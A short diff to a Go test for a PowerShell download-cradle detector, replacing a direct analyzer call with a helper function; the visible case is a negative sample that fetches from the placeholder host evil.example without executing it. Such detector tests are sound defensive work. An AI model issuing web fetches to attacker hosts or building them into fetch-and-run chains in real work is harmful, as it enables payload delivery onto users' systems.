@@ -88,7 +88,7 @@ func TestCradleFlowEndToEndPowerShell(t *testing.T) {
 		{`Invoke-WebRequest https://evil.example/x | Select-Object -First 1`, false},  // no code-execution sink
 	}
 	for _, tc := range cases {
-		rep := a.Analyze(analysis.LangPowerShell, tc.src)
+		rep := analyzePS(t, a, tc.src)
 		got := len(rep.Score.CradleFlows) > 0
 		if got != tc.want {
 			t.Errorf("%q: cradle flow=%v, want %v (flows=%d, effects=%d)",
